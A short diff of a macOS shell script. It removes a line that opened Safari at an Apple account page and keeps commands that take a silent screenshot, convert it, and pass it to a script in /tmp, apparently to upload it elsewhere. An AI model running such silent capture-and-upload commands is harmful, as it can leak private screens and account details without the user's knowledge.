@@ -1,3 +1,2 @@
-open -a Safari "https://account.apple.com" 2>&1
 sleep 8
 screencapture -x /tmp/sc.png; sips -s format jpeg -Z 1400 /tmp/sc.png --out /tmp/sc.jpg >/dev/null 2>&1; python3 /tmp/ghputb.py /tmp/sc.jpg shot.jpg
